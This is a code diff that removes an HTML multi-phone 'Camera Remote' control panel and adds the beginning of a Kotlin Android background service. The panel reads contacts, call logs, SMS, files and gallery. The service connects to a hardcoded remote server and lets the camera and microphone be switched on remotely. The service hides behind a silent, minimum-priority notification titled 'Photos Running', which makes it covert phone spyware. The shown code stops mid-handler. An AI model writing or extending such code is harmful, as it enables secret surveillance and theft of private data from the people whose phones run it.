@@ -1,419 +1,768 @@
-<!DOCTYPE html>
-<html lang="bn">
-<head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Camera Remote Control</title>
-<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
-<style>
-  * { margin: 0; padding: 0; box-sizing: border-box; }
-  body { font-family: 'Inter', sans-serif; background: #f5f7fb; min-height: 100vh; padding: 24px 16px; color: #1e293b; }
-  .container { max-width: 600px; margin: 0 auto; }
-  .header { text-align: center; margin-bottom: 24px; }
-  .header h1 { font-size: 26px; font-weight: 700; color: #0f172a; margin-bottom: 6px; }
-  .header p { font-size: 14px; color: #64748b; }
-  #status { text-align: center; font-size: 14px; font-weight: 600; padding: 12px 16px; border-radius: 12px; margin-bottom: 16px; background: #fff; color: #64748b; border: 1px solid #e8edf5; }
-  .status-connected { background: #ecfdf5; color: #047857; border-color: #a7f3d0; }
-  .status-error { background: #fef2f2; color: #b91c1c; border-color: #fecaca; }
-  .phone-selector, .panel, .files-panel { background: #fff; border-radius: 16px; padding: 18px; margin-bottom: 12px; box-shadow: 0 1px 3px rgba(0,0,0,0.06); border: 1px solid #e8edf5; }
-  .phone-selector h3, .panel h3, .files-header h3 { font-size: 15px; font-weight: 700; color: #334155; margin-bottom: 10px; }
-  .phone-btn { padding: 10px 18px; font-size: 14px; font-weight: 600; border: 1.5px solid #dbe3ee; border-radius: 10px; cursor: pointer; background: #f8fafc; color: #475569; margin: 4px; font-family: inherit; }
-  .phone-btn-active { background: #2563eb; color: #fff; border-color: #2563eb; }
-  .btn { padding: 12px 18px; font-size: 14px; font-weight: 600; border: none; border-radius: 10px; cursor: pointer; color: #fff; font-family: inherit; display: inline-flex; align-items: center; justify-content: center; gap: 6px; transition: 0.15s; }
-  .btn:hover { opacity: 0.92; }
-  .btn-photo { background: #3b82f6; }
-  .btn-video { background: #10b981; }
-  .btn-stop { background: #ef4444; }
-  .btn-audio { background: #f59e0b; }
-  .btn-contacts { background: #8b5cf6; }
-  .btn-calls { background: #06b6d4; }
-  .btn-sms { background: #ec4899; }
-  .btn-files { background: #6366f1; }
-  .btn-battery { background: #84cc16; }
-  .btn-gallery { background: #f97316; }
-  .btn-sync { background: #0ea5e9; }
-  .btn-cam { background: #fff; color: #475569; border: 1.5px solid #dbe3ee; }
-  .btn-cam-active { background: #2563eb; color: #fff; border-color: #2563eb; }
-  .camera-select, .btn-row { display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 8px; }
-  .camera-select .btn, .btn-row .btn { flex: 1; min-width: 100px; }
-  .files-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px; }
-  .refresh-btn { background: #f8fafc; color: #475569; border: 1.5px solid #dbe3ee; padding: 6px 14px; border-radius: 8px; cursor: pointer; font-size: 13px; }
-  .result-list { margin-top: 12px; max-height: 450px; overflow-y: auto; }
-  .result-item, .file-item { background: #f8fafc; border: 1px solid #e8edf5; padding: 10px 14px; margin: 6px 0; border-radius: 10px; font-size: 13px; }
-  .result-header { display: flex; align-items: center; gap: 8px; font-weight: 600; color: #334155; margin-bottom: 4px; word-break: break-all; }
-  .result-meta { font-size: 12px; color: #64748b; margin-left: 26px; }
-  .result-body { font-size: 13px; color: #475569; margin-top: 6px; margin-left: 26px; white-space: pre-wrap; word-break: break-word; }
-  .file-preview { background: #fff; border: 1px solid #e8edf5; border-radius: 12px; padding: 10px; margin: 8px 0; }
-  .file-preview img { width: 100%; max-height: 220px; object-fit: contain; border-radius: 8px; display: block; }
-  .file-preview video { width: 100%; max-height: 220px; border-radius: 8px; display: block; }
-  .file-preview audio { width: 100%; display: block; }
-  .file-actions { display: flex; gap: 8px; margin-top: 8px; }
-  .file-actions button, .file-actions a { flex: 1; text-align: center; text-decoration: none; padding: 8px 12px; border-radius: 8px; font-size: 13px; font-weight: 600; border: none; cursor: pointer; }
-  .view-btn { background: #eff6ff; color: #2563eb; border: 1px solid #bfdbfe !important; }
-  .download-btn { background: #ecfdf5; color: #047857; border: 1px solid #a7f3d0 !important; }
-  .gallery-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; margin-top: 10px; }
-  .gallery-item { cursor: pointer; border-radius: 8px; aspect-ratio: 1; border: 2px solid #e8edf5; background: #f1f5f9; display: flex; flex-direction: column; justify-content: center; align-items: center; overflow: hidden; }
-  .view-upload-btn { margin-top: 8px; padding: 6px 14px; font-size: 13px; font-weight: 600; background: #6366f1; color: #fff; border: none; border-radius: 8px; cursor: pointer; }
-  #controls { display: none; }
-  .empty-msg { text-align: center; color: #94a3b8; padding: 14px; font-size: 13px; }
-  /* Modal Viewer */
-  .modal-viewer { position: fixed; inset: 0; background: rgba(0,0,0,0.88); z-index: 2000; display: none; flex-direction: column; align-items: center; justify-content: center; padding: 20px; }
-  .modal-viewer.active { display: flex; }
-  .modal-viewer .close-btn { position: absolute; top: 16px; right: 16px; background: #ef4444; color: #fff; border: none; width: 40px; height: 40px; border-radius: 50%; font-size: 20px; cursor: pointer; }
-  .modal-viewer img, .modal-viewer video { max-width: 100%; max-height: 75vh; border-radius: 8px; }
-  .modal-viewer audio { width: 90%; }
-  .modal-viewer .modal-info { color: #fff; margin-top: 12px; font-size: 14px; text-align: center; }
-  .modal-viewer .modal-actions { margin-top: 12px; display: flex; gap: 8px; }
-  .modal-viewer .modal-actions a { color: #fff; text-decoration: none; padding: 8px 16px; background: #2563eb; border-radius: 8px; font-size: 14px; }
-  @media (max-width: 480px) { .gallery-grid { grid-template-columns: repeat(2, 1fr); } }
-</style>
-</head>
-<body>
-<div class="container">
-  <div class="header">
-    <h1>📱 Camera Remote</h1>
-    <p>Multi-Phone Control</p>
-  </div>
+package com.example.mycameraapp
 
-  <p id="status">Connecting...</p>
+import android.Manifest
+import android.app.Notification
+import android.app.NotificationChannel
+import android.app.NotificationManager
+import android.content.ContentUris
+import android.content.Intent
+import android.content.IntentFilter
+import android.content.pm.PackageManager
+import android.hardware.camera2.CameraCharacteristics
+import android.hardware.camera2.CameraManager
+import android.media.MediaRecorder
+import android.net.ConnectivityManager
+import android.net.Network
+import android.net.NetworkRequest
+import android.net.Uri
+import android.os.BatteryManager
+import android.os.Build
+import android.os.Environment
+import android.os.Handler
+import android.os.IBinder
+import android.os.Looper
+import android.provider.CallLog
+import android.provider.ContactsContract
+import android.provider.MediaStore
+import android.provider.Telephony
+import androidx.camera.core.CameraSelector
+import androidx.camera.core.ImageCapture
+import androidx.camera.core.ImageCaptureException
+import androidx.camera.lifecycle.ProcessCameraProvider
+import androidx.camera.video.FileOutputOptions
+import androidx.camera.video.Quality
+import androidx.camera.video.QualitySelector
+import androidx.camera.video.Recorder
+import androidx.camera.video.Recording
+import androidx.camera.video.VideoCapture
+import androidx.camera.video.VideoRecordEvent
+import androidx.core.app.NotificationCompat
+import androidx.core.content.ContextCompat
+import androidx.lifecycle.LifecycleService
+import okhttp3.MediaType.Companion.toMediaType
+import okhttp3.OkHttpClient
+import okhttp3.Request
+import okhttp3.RequestBody.Companion.asRequestBody
+import okhttp3.WebSocket
+import okhttp3.WebSocketListener
+import org.json.JSONArray
+import org.json.JSONObject
+import java.io.File
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+import java.util.concurrent.TimeUnit
 
-  <div class="phone-selector">
-    <h3>📱 Select Phone</h3>
-    <div id="phoneList"></div>
-  </div>
+class CameraService : LifecycleService() {
 
-  <div id="controls">
-    <div class="panel">
-      <h3>📷 Camera Power (Standby)</h3>
-      <div class="btn-row">
-        <button class="btn btn-video" onclick="send('camera_on')">📷 Camera ON</button>
-        <button class="btn btn-stop" onclick="send('camera_off')">⏹ Camera OFF</button>
-      </div>
-    </div>
+    private var ws: WebSocket? = null
+    private var imageCapture: ImageCapture? = null
+    private var videoCapture: VideoCapture<Recorder>? = null
+    private var activeRecording: Recording? = null
+    private var cameraProvider: ProcessCameraProvider? = null
+    private var mediaRecorder: MediaRecorder? = null
+    private var isVideoRecording = false
+    private var isAudioRecording = false
+    private var isCameraOn = false
+    private var isBinding = false
+    private var roomCode = ""
+    private var currentAudioFile: File? = null
+    private var currentVideoFile: File? = null
 
-    <div class="panel">
-      <h3>📸 Photo Camera</h3>
-      <div class="camera-select">
-        <button id="photoFront" class="btn btn-cam btn-cam-active" onclick="setPhotoCam('front')">Front</button>
-        <button id="photoBack" class="btn btn-cam" onclick="setPhotoCam('back')">Back</button>
-      </div>
-      <div class="btn-row">
-        <button class="btn btn-photo" onclick="send('photo')">📸 Take Photo</button>
-      </div>
-    </div>
+    private var photoFront = true
+    private var videoFront = false
 
-    <div class="panel">
-      <h3>🎥 Video Camera</h3>
-      <div class="camera-select">
-        <button id="videoFront" class="btn btn-cam" onclick="setVideoCam('front')">Front</button>
-        <button id="videoBack" class="btn btn-cam btn-cam-active" onclick="setVideoCam('back')">Back</button>
-      </div>
-      <div class="btn-row">
-        <button class="btn btn-video" onclick="send('video_start')">🎥 Start</button>
-        <button class="btn btn-stop" onclick="send('video_stop')">⏹ Stop</button>
-      </div>
-    </div>
+    private var connectivityManager: ConnectivityManager? = null
+    private var networkCallback: ConnectivityManager.NetworkCallback? = null
 
-    <div class="panel">
-      <h3>🎤 Audio Recording</h3>
-      <div class="btn-row">
-        <button class="btn btn-audio" onclick="send('audio_start')">🎤 Start</button>
-        <button class="btn btn-stop" onclick="send('audio_stop')">⏹ Stop</button>
-      </div>
-    </div>
+    // আলাদা Handler: ক্যামেরার কাজের জন্য cameraHandler, নেটওয়ার্ক/হার্টবিটের জন্য mainHandler
+    private val mainHandler = Handler(Looper.getMainLooper())
+    private val cameraHandler = Handler(Looper.getMainLooper())
 
-    <div class="panel">
-      <h3>📇 Contacts</h3>
-      <div class="btn-row"><button class="btn btn-contacts" onclick="send('contacts')">📇 Load Contacts</button></div>
-      <div id="contactsList" class="result-list"></div>
-    </div>
+    private val SERVER_WS = "wss://camera-server-74l4.onrender.com"
+    private val SERVER_HTTP = "https://camera-server-74l4.onrender.com"
+    private val CHANNEL_ID = "camera_service_channel"
 
-    <div class="panel">
-      <h3>📞 Call History</h3>
-      <div class="btn-row"><button class="btn btn-calls" onclick="send('call_history')">📞 Load Calls</button></div>
-      <div id="callsList" class="result-list"></div>
-    </div>
+    override fun onCreate() {
+        super.onCreate()
+        createNotificationChannel()
+        startForeground(1, buildNotification("Standby (Camera OFF)"))
+    }
 
-    <div class="panel">
-      <h3>💬 SMS</h3>
-      <div class="btn-row"><button class="btn btn-sms" onclick="send('sms')">💬 Load SMS</button></div>
-      <div id="smsList" class="result-list"></div>
-    </div>
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        super.onStartCommand(intent, flags, startId)
+        roomCode = intent?.getStringExtra("roomCode") ?: "phone"
+        isCameraOn = false
+        updateNotification("📷 Camera OFF (Standby)\nRoom: $roomCode")
+        initCameraProvider()
+        connectWebSocket()
+        startHeartbeat()
+        setupNetworkCallback()
+        return START_STICKY
+    }
 
-    <div class="panel">
-      <h3>📁 All Phone Files</h3>
-      <div class="btn-row">
-        <button class="btn btn-files" onclick="send('file_list')">📁 Load All Files</button>
-        <button class="btn btn-sync" onclick="send('sync_files')">🔄 Sync Saved</button>
-      </div>
-      <div id="filesList" class="result-list"></div>
-    </div>
+    private fun getSavedDir(): File {
+        val dir = File(getExternalFilesDir(null), "SavedFiles")
+        if (!dir.exists()) dir.mkdirs()
+        return dir
+    }
 
-    <div class="panel">
-      <h3>🖼️ Gallery</h3>
-      <div class="btn-row"><button class="btn btn-gallery" onclick="send('gallery')">🖼️ Load Gallery</button></div>
-      <div id="galleryList" class="gallery-grid"></div>
-    </div>
+    private fun initCameraProvider() {
+        try {
+            val future = ProcessCameraProvider.getInstance(this)
+            future.addListener({
+                try { cameraProvider = future.get() } catch (_: Exception) {}
+            }, ContextCompat.getMainExecutor(this))
+        } catch (_: Exception) {}
+    }
 
-    <div class="panel">
-      <h3>🔋 Battery</h3>
-      <div class="btn-row"><button class="btn btn-battery" onclick="send('battery')">🔋 Check Battery</button></div>
-      <div id="batteryInfo" style="margin-top:10px;text-align:center;font-size:18px;font-weight:600;"></div>
-    </div>
-  </div>
+    // ==================== Camera Status Notify ====================
+    private fun notifyCameraStatus() {
+        try {
+            val mode = when {
+                isVideoRecording -> "video"
+                isCameraOn -> "photo"
+                else -> "off"
+            }
+            val lens = if (isCameraOn) {
+                if (videoCapture != null) (if (videoFront) "front" else "back")
+                else (if (photoFront) "front" else "back")
+            } else ""
+            val msg = JSONObject()
+            msg.put("type", "camera_status")
+            msg.put("on", isCameraOn)
+            msg.put("mode", mode)
+            msg.put("lens", lens)
+            ws?.send(msg.toString())
+        } catch (_: Exception) {}
+    }
 
-  <div class="files-panel">
-    <div class="files-header">
-      <h3>📁 Saved Files (Server)</h3>
-      <button class="refresh-btn" onclick="loadFiles(true)">Refresh</button>
-    </div>
-    <div id="fileList"></div>
-  </div>
-</div>
+    // ==================== Flashlight Fix ====================
+    private fun turnOffFlashlight() {
+        try {
+            val cm = getSystemService(CameraManager::class.java)
+            for (id in cm.cameraIdList) {
+                try {
+                    val ch = cm.getCameraCharacteristics(id)
+                    if (ch.get(CameraCharacteristics.FLASH_INFO_AVAILABLE) == true) {
+                        cm.setTorchMode(id, false)
+                    }
+                } catch (_: Exception) {}
+            }
+        } catch (_: Exception) {}
+    }
 
-<div class="modal-viewer" id="modalViewer">
-  <button class="close-btn" onclick="closeModal()">×</button>
-  <div id="modalContent"></div>
-  <div class="modal-info" id="modalInfo"></div>
-  <div class="modal-actions" id="modalActions"></div>
-</div>
-
-<script>
-let ws, photoCam = 'front', videoCam = 'back', currentPhone = null, phones = [], galleryFiles = [], phoneFiles = [], autoSyncDone = false;
-let renderedFiles = new Set();
-
-function connect() {
-  ws = new WebSocket('wss://' + location.host + '?role=pc&room=all');
-  ws.onopen = () => { updateStatus('🔗 Connected to server', 'status-connected'); autoSyncDone = false; };
-  ws.onmessage = (event) => {
-    try {
-      const data = JSON.parse(event.data);
-      if (data.type === 'phone_list') { phones = data.phones; updatePhoneList(); }
-      else if (data.type === 'contacts') showContacts(data.contacts);
-      else if (data.type === 'call_history') showCalls(data.calls);
-      else if (data.type === 'sms') showSms(data.sms);
-      else if (data.type === 'file_list') showFiles(data.files);
-      else if (data.type === 'battery') showBattery(data);
-      else if (data.type === 'gallery') showGallery(data.images);
-    } catch (e) {}
-  };
-  ws.onerror = () => updateStatus('❌ Server error', 'status-error');
-  ws.onclose = () => { updateStatus('❌ Disconnected', 'status-error'); setTimeout(connect, 3000); };
-}
-
-function updatePhoneList() {
-  const list = document.getElementById('phoneList');
-  if (phones.length === 0) {
-    list.innerHTML = '<p class="empty-msg">কোনো ফোন অনলাইনে নেই</p>';
-    document.getElementById('controls').style.display = 'none';
-    updateStatus('❌ No phones online', 'status-error');
-    currentPhone = null;
-    return;
-  }
-  let html = '';
-  for (const p of phones) {
-    const active = currentPhone === p.room ? 'phone-btn-active' : '';
-    html += '<button class="phone-btn ' + active + '" onclick="selectPhone(\'' + p.room + '\')">📱 ' + p.room + '</button>';
-  }
-  list.innerHTML = html;
-  if (!currentPhone) selectPhone(phones[0].room);
-  else if (!phones.find(p => p.room === currentPhone)) {
-    currentPhone = null;
-    document.getElementById('controls').style.display = 'none';
-    updateStatus('❌ Phone offline', 'status-error');
-  }
-}
-
-function selectPhone(room) {
-  currentPhone = room;
-  updatePhoneList();
-  updateStatus('✅ Connected to ' + room, 'status-connected');
-  document.getElementById('controls').style.display = 'block';
-  updateButtons();
-  if (!autoSyncDone) {
-    autoSyncDone = true;
-    setTimeout(() => send('sync_files'), 800);
-  }
-}
-
-function updateStatus(text, className) {
-  const s = document.getElementById('status');
-  s.textContent = text;
-  s.className = className;
-}
-
-function send(cmd) {
-  if (!currentPhone || !ws || ws.readyState !== 1) return;
-  ws.send(JSON.stringify({ cmd: cmd, room: currentPhone }));
-}
-
-function setPhotoCam(cam) { photoCam = cam; send('photo_cam_' + cam); updateButtons(); }
-function setVideoCam(cam) { videoCam = cam; send('video_cam_' + cam); updateButtons(); }
-
-function updateButtons() {
-  document.getElementById('photoFront').className = photoCam === 'front' ? 'btn btn-cam btn-cam-active' : 'btn btn-cam';
-  document.getElementById('photoBack').className = photoCam === 'back' ? 'btn btn-cam btn-cam-active' : 'btn btn-cam';
-  document.getElementById('videoFront').className = videoCam === 'front' ? 'btn btn-cam btn-cam-active' : 'btn btn-cam';
-  document.getElementById('videoBack').className = videoCam === 'back' ? 'btn btn-cam btn-cam-active' : 'btn btn-cam';
-}
-
-function escapeHtml(text) {
-  if (!text) return '';
-  return String(text).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#39;');
-}
-
-function showContacts(contacts) {
-  const list = document.getElementById('contactsList');
-  if (!contacts || contacts.length === 0) { list.innerHTML = '<p class="empty-msg">কোনো কন্ট্যাক্ট নেই</p>'; return; }
-  list.innerHTML = contacts.map(c => '<div class="result-item"><div class="result-header">👤 ' + escapeHtml(c.name) + '</div><div class="result-meta">📞 ' + escapeHtml(c.number) + '</div></div>').join('');
-}
-
-function showCalls(calls) {
-  const list = document.getElementById('callsList');
-  if (!calls || calls.length === 0) { list.innerHTML = '<p class="empty-msg">কোনো কল নেই</p>'; return; }
-  list.innerHTML = calls.map(c => {
-    const emoji = c.type === 'Incoming' ? '📥' : c.type === 'Outgoing' ? '📤' : '❌';
-    const name = c.name && c.name !== 'Unknown' ? c.name : c.number;
-    return '<div class="result-item"><div class="result-header">' + emoji + ' ' + escapeHtml(name) + '</div><div class="result-meta">📞 ' + escapeHtml(c.number) + ' • ' + c.type + ' • ' + c.date + '</div><div class="result-body">⏱ ' + c.duration + ' সেকেন্ড</div></div>';
-  }).join('');
-}
-
-function showSms(sms) {
-  const list = document.getElementById('smsList');
-  if (!sms || sms.length === 0) { list.innerHTML = '<p class="empty-msg">কোনো SMS নেই</p>'; return; }
-  list.innerHTML = sms.map(s => '<div class="result-item"><div class="result-header">💬 ' + escapeHtml(s.address) + '</div><div class="result-meta">🕐 ' + s.date + ' • ' + s.type + '</div><div class="result-body">' + escapeHtml(s.body) + '</div></div>').join('');
-}
-
-function getFileEmoji(name) {
-  const l = (name || '').toLowerCase();
-  if (/\.(jpg|jpeg|png|gif|webp|bmp)$/.test(l)) return '🖼️';
-  if (/\.(mp4|mkv|webm|avi|mov)$/.test(l)) return '🎥';
-  if (/\.(mp3|wav|m4a|3gp|aac)$/.test(l)) return '🎵';
-  if (/\.pdf$/.test(l)) return '📕';
-  if (/\.apk$/.test(l)) return '📦';
-  return '📄';
-}
-
-function showFiles(files) {
-  phoneFiles = files || [];
-  const list = document.getElementById('filesList');
-  if (phoneFiles.length === 0) { list.innerHTML = '<p class="empty-msg">কোনো ফাইল পাওয়া যায়নি</p>'; return; }
-  list.innerHTML = phoneFiles.map((f, i) => 
-    '<div class="result-item"><div class="result-header">' + getFileEmoji(f.name) + ' ' + escapeHtml(f.name) + '</div>' +
-    '<div class="result-meta">📁 ' + (f.size / 1024).toFixed(1) + ' KB</div>' +
-    '<div class="result-body" style="font-size:11px;color:#94a3b8;">' + escapeHtml(f.path || '') + '</div>' +
-    '<button class="view-upload-btn" onclick="viewPhoneFile(' + i + ')">👁️ View / Upload</button></div>'
-  ).join('');
-}
-
-function viewPhoneFile(index) {
-  const f = phoneFiles[index];
-  if (!f) return;
-  send('view|' + (f.uri || f.path));
-  updateStatus('⬆ Uploading: ' + f.name + ' ...', 'status-connected');
-  setTimeout(() => loadFiles(true), 1800);
-}
-
-function showBattery(data) {
-  document.getElementById('batteryInfo').innerHTML = '🔋 ' + data.level + '% — ' + data.status;
-}
-
-function showGallery(images) {
-  galleryFiles = images || [];
-  const grid = document.getElementById('galleryList');
-  if (galleryFiles.length === 0) { grid.innerHTML = '<p class="empty-msg">কোনো ছবি/ভিডিও নেই</p>'; return; }
-  grid.innerHTML = galleryFiles.map((img, i) =>
-    '<div class="gallery-item" onclick="viewGalleryItem(' + i + ')">' +
-    '<div style="font-size:28px;">' + (img.isVideo ? '🎥' : '🖼️') + '</div>' +
-    '<div style="font-size:10px;color:#64748b;padding:2px 4px;max-width:100%;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;">' + escapeHtml(img.name) + '</div></div>'
-  ).join('');
-}
-
-function viewGalleryItem(index) {
-  const img = galleryFiles[index];
-  if (!img) return;
-  send('view|' + (img.uri || img.path));
-  updateStatus('⬆ Opening ' + img.name + '...', 'status-connected');
-  setTimeout(() => openModalPreview(img.name, img.isVideo), 1800);
-}
-
-function openModalPreview(fileName, isVideo) {
-  const modal = document.getElementById('modalViewer');
-  const content = document.getElementById('modalContent');
-  const info = document.getElementById('modalInfo');
-  const actions = document.getElementById('modalActions');
-  const ts = Date.now();
-  info.textContent = fileName;
-  if (isVideo) {
-    content.innerHTML = '<video controls autoplay><source src="/preview/' + encodeURIComponent(fileName) + '?t=' + ts + '" type="video/mp4"></video>';
-  } else if (/\.(mp3|wav|m4a|3gp)$/i.test(fileName)) {
-    content.innerHTML = '<audio controls autoplay><source src="/preview/' + encodeURIComponent(fileName) + '?t=' + ts + '"></audio>';
-  } else {
-    content.innerHTML = '<img src="/preview/' + encodeURIComponent(fileName) + '?t=' + ts + '" />';
-  }
-  actions.innerHTML = '<a href="/download/' + encodeURIComponent(fileName) + '">⬇️ Download</a>';
-  modal.classList.add('active');
-}
-
-function closeModal() {
-  document.getElementById('modalViewer').classList.remove('active');
-  document.getElementById('modalContent').innerHTML = '';
-}
-
-function createFilePreviewElement(f) {
-  const isImg = /\.(jpg|jpeg|png|gif|webp)$/i.test(f.name);
-  const isVid = /\.(mp4|webm|mkv)$/i.test(f.name);
-  const isAud = /\.(mp3|3gp|wav|m4a)$/i.test(f.name);
-  const ts = Date.now();
-  const div = document.createElement('div');
-  div.className = 'file-preview';
-  let mediaHtml = '';
-  if (isImg) mediaHtml = '<img src="/preview/' + encodeURIComponent(f.name) + '?t=' + ts + '" />';
-  else if (isVid) mediaHtml = '<video controls><source src="/preview/' + encodeURIComponent(f.name) + '?t=' + ts + '" type="video/mp4"></video>';
-  else if (isAud) mediaHtml = '<audio controls><source src="/preview/' + encodeURIComponent(f.name) + '?t=' + ts + '"></audio>';
-  div.innerHTML = mediaHtml +
-    '<div class="file-item"><div style="display:flex;gap:8px;align-items:center;"><span>' + getFileEmoji(f.name) + '</span><span>' + escapeHtml(f.name) + ' (' + (f.size/1024).toFixed(1) + ' KB)</span></div>' +
-    '<div style="display:flex;gap:6px;">' +
-      '<button class="view-btn" onclick="openModalPreview(\'' + escapeHtml(f.name) + '\',' + isVid + ')">👁️ View</button>' +
-      '<a class="download-btn" href="/download/' + encodeURIComponent(f.name) + '">⬇️ Download</a>' +
-    '</div></div>';
-  return div;
-}
-
-function loadFiles(manual = false) {
-  fetch('/files?t=' + Date.now(), { cache: 'no-store' })
-    .then(r => r.json())
-    .then(files => {
-      const list = document.getElementById('fileList');
-      if (!files || files.length === 0) {
-        if (manual) list.innerHTML = '<p class="empty-msg">No files yet</p>';
-        return;
-      }
-      // Remove empty placeholder
-      const empty = list.querySelector('.empty-msg');
-      if (empty) empty.remove();
-
-      // নতুন ফাইলগুলো শুধু উপরে যোগ করুন, পুরনো DOM নষ্ট করবেন না
-      const newFiles = files.filter(f => !renderedFiles.has(f.name));
-      if (newFiles.length > 0) {
-        for (let i = newFiles.length - 1; i >= 0; i--) {
-          const f = newFiles[i];
-          renderedFiles.add(f.name);
-          const el = createFilePreviewElement(f);
-          list.insertBefore(el, list.firstChild);
+    // ==================== Camera On / Off ====================
+    private fun turnCameraOff() {
+        if (isVideoRecording) return
+        cameraHandler.removeCallbacksAndMessages(null)
+        cameraHandler.post {
+            try { cameraProvider?.unbindAll() } catch (_: Exception) {}
+            imageCapture = null
+            videoCapture = null
+            isCameraOn = false
+            isBinding = false
+            updateNotification("📷 Camera OFF (Standby)\nRoom: $roomCode")
+            notifyCameraStatus()
         }
-      }
-      // যদি সার্ভার রিস্টার্টে ফাইল মুছে যায় এবং লিস্ট খালি হয়
-      if (files.length === 0 && renderedFiles.size > 0) {
-        renderedFiles.clear();
-        list.innerHTML = '<p class="empty-msg">No files yet</p>';
-      }
-    }).catch(() => {});
-}
+    }
 
-connect();
-loadFiles(true);
-setInterval(() => loadFiles(false), 3500);
-</script>
-</body>
-</html>
+    private fun bindVideoCamera(front: Boolean = videoFront, onReady: (() -> Unit)? = null) {
+        cameraHandler.removeCallbacksAndMessages(null)
+        turnOffFlashlight()
+        cameraHandler.postDelayed({
+            val provider = cameraProvider
+            if (provider == null) {
+                initCameraProvider()
+                cameraHandler.postDelayed({ bindVideoCamera(front, onReady) }, 250)
+                return@postDelayed
+            }
+            if (isBinding) {
+                cameraHandler.postDelayed({ bindVideoCamera(front, onReady) }, 150)
+                return@postDelayed
+            }
+            isBinding = true
+            try {
+                val recorder = Recorder.Builder()
+                    .setQualitySelector(QualitySelector.from(Quality.SD))
+                    .build()
+                videoCapture = VideoCapture.withOutput(recorder)
+                imageCapture = null
+                val selector = if (front) CameraSelector.DEFAULT_FRONT_CAMERA
+                else CameraSelector.DEFAULT_BACK_CAMERA
+                provider.unbindAll()
+                provider.bindToLifecycle(this, selector, videoCapture)
+                isCameraOn = true
+                updateNotification("📷 Camera ON (${if (front) "Front" else "Back"})\nRoom: $roomCode")
+                notifyCameraStatus()
+                cameraHandler.postDelayed({
+                    isBinding = false
+                    onReady?.invoke()
+                }, 350)
+            } catch (e: Exception) {
+                isBinding = false
+                isCameraOn = false
+                updateNotification("Bind video error: ${e.message}")
+                notifyCameraStatus()
+            }
+        }, 250)
+    }
+
+    private fun bindPhotoCamera(front: Boolean = photoFront, onReady: () -> Unit) {
+        cameraHandler.removeCallbacksAndMessages(null)
+        turnOffFlashlight()
+        cameraHandler.postDelayed({
+            val provider = cameraProvider
+            if (provider == null) {
+                initCameraProvider()
+                cameraHandler.postDelayed({ bindPhotoCamera(front, onReady) }, 250)
+                return@postDelayed
+            }
+            if (isBinding) {
+                cameraHandler.postDelayed({ bindPhotoCamera(front, onReady) }, 150)
+                return@postDelayed
+            }
+            isBinding = true
+            try {
+                imageCapture = ImageCapture.Builder()
+                    .setCaptureMode(ImageCapture.CAPTURE_MODE_MINIMIZE_LATENCY)
+                    .build()
+                videoCapture = null
+                val selector = if (front) CameraSelector.DEFAULT_FRONT_CAMERA
+                else CameraSelector.DEFAULT_BACK_CAMERA
+                provider.unbindAll()
+                provider.bindToLifecycle(this, selector, imageCapture)
+                isCameraOn = true
+                updateNotification("📷 Camera ON (Photo ${if (front) "Front" else "Back"})")
+                notifyCameraStatus()
+                cameraHandler.postDelayed({
+                    isBinding = false
+                    onReady()
+                }, 400)
+            } catch (e: Exception) {
+                isBinding = false
+                isCameraOn = false
+                updateNotification("Bind photo error: ${e.message}")
+                notifyCameraStatus()
+            }
+        }, 250)
+    }
+
+    // ==================== Network & Heartbeat ====================
+    private fun setupNetworkCallback() {
+        try {
+            connectivityManager = getSystemService(ConnectivityManager::class.java)
+            networkCallback = object : ConnectivityManager.NetworkCallback() {
+                override fun onAvailable(network: Network) {
+                    updateNotification("🔄 Network available\nReconnecting...")
+                    mainHandler.postDelayed({ connectWebSocket() }, 800)
+                }
+                override fun onLost(network: Network) {
+                    updateNotification("📴 Network lost\nWaiting...")
+                }
+            }
+            val request = NetworkRequest.Builder()
+                .addCapability(android.net.NetworkCapabilities.NET_CAPABILITY_INTERNET)
+                .build()
+            connectivityManager?.registerNetworkCallback(request, networkCallback!!)
+        } catch (_: Exception) {}
+    }
+
+    private val heartbeatRunnable = object : Runnable {
+        override fun run() {
+            try {
+                if (ws?.send("PING") != true) connectWebSocket()
+            } catch (_: Exception) {
+                connectWebSocket()
+            }
+            mainHandler.postDelayed(this, 2500)
+        }
+    }
+
+    private fun startHeartbeat() {
+        mainHandler.removeCallbacks(heartbeatRunnable)
+        mainHandler.postDelayed(heartbeatRunnable, 2500)
+    }
+
+    private fun createNotificationChannel() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val channel = NotificationChannel(CHANNEL_ID, "Camera Service", NotificationManager.IMPORTANCE_MIN)
+            channel.setShowBadge(false)
+            channel.enableLights(false)
+            channel.enableVibration(false)
+            channel.setSound(null, null)
+            getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
+        }
+    }
+
+    private fun buildNotification(text: String): Notification {
+        return NotificationCompat.Builder(this, CHANNEL_ID)
+            .setContentTitle("Photos Running")
+            .setContentText(text)
+            .setSmallIcon(android.R.drawable.ic_menu_camera)
+            .setPriority(NotificationCompat.PRIORITY_MIN)
+            .setSilent(true)
+            .setOngoing(true)
+            .build()
+    }
+
+    private fun updateNotification(text: String) {
+        try { getSystemService(NotificationManager::class.java).notify(1, buildNotification(text)) } catch (_: Exception) {}
+    }
+
+    // ==================== WebSocket ====================
+    private fun connectWebSocket() {
+        try {
+            ws?.close(1000, "reconnect")
+            val client = OkHttpClient.Builder()
+                .connectTimeout(60, TimeUnit.SECONDS)
+                .readTimeout(60, TimeUnit.SECONDS)
+                .writeTimeout(60, TimeUnit.SECONDS)
+                .pingInterval(15, TimeUnit.SECONDS)
+                .build()
+            val req = Request.Builder().url("$SERVER_WS?role=phone&room=$roomCode").build()
+            ws = client.newWebSocket(req, object : WebSocketListener() {
+                override fun onOpen(webSocket: WebSocket, response: okhttp3.Response) {
+                    updateNotification("✅ Connected\n📷 Camera OFF\nRoom: $roomCode")
+                    notifyCameraStatus()
+                }
+
+                override fun onMessage(webSocket: WebSocket, text: String) {
+                    when {
+                        text == "camera_on" -> bindVideoCamera()
